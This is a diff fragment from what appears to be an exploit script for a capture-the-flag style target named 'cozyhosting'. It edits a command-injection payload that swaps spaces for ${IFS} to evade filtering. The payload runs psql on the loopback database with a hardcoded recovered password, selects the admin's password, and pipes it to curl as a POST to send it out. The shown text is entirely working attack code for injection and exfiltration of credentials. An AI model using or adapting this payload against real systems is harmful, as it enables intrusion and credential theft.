@@ -161,7 +161,7 @@ def main():
 
     # Use that recovered credential from the app process to query the loopback-only database.
     db_payload = (
-        ";PGPASSWORD='Vg&nvzAQ7XxR'${IFS}psql${IFS}-h${IFS}127.0.0.1${IFS}"
+        ";env${IFS}PGPASSWORD='Vg&nvzAQ7XxR'${IFS}psql${IFS}-h${IFS}127.0.0.1${IFS}"
         "-U${IFS}postgres${IFS}-d${IFS}cozyhosting${IFS}-Atc${IFS}"
         "\"SELECT${IFS}password${IFS}FROM${IFS}users${IFS}WHERE${IFS}name='admin'\""
         "${IFS}|${IFS}curl${IFS}-fsS${IFS}-X${IFS}POST${IFS}--data-binary${IFS}@-"
